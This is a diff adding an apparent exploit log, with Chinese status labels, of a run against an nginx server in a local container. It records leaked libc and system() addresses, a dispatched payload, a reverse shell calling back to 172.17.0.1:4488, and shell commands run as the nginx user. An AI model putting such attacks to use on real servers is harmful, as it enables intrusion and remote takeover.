@@ -1,0 +1,22 @@
+[*] 形态=官方默认(user nginx) | 目标 127.0.0.1:19445 | 回连 172.17.0.1:4488 | 载荷 50B
+
+===== 尝试 1/4 =====
+12:26:12 INFO address-directed libc symbols resolved in-band: libc=0x7f07fe89b000 system=0x7f07fe8ee090
+12:26:12 INFO late target-owned execution record installed; releasing final response byte
+12:26:14 INFO payload dispatched in 107.37s: H=0x556920bfb8a0 nginx=0x5568ecd84840 libc=0x7f07fe89b000 profile=golden-nginx-1.31.8-debian13-amd64 plaintext=119.02 GiB auxiliaries=16; use an external command oracle to confirm execution
+===== 成功（尝试 1） =====
+[*] 监听 172.17.0.1:4488 ...
+[+] SHELL 回连：172.17.0.2:52178
+[*] PTY 升级 ...
+[*] PTY: /dev/pts/0
+
+[$] id
+    uid=101(nginx) gid=101(nginx) groups=101(nginx)
+
+[$] tty
+    /dev/pts/0
+
+[$] hostname
+    391201778c56
+
+[*] 完成
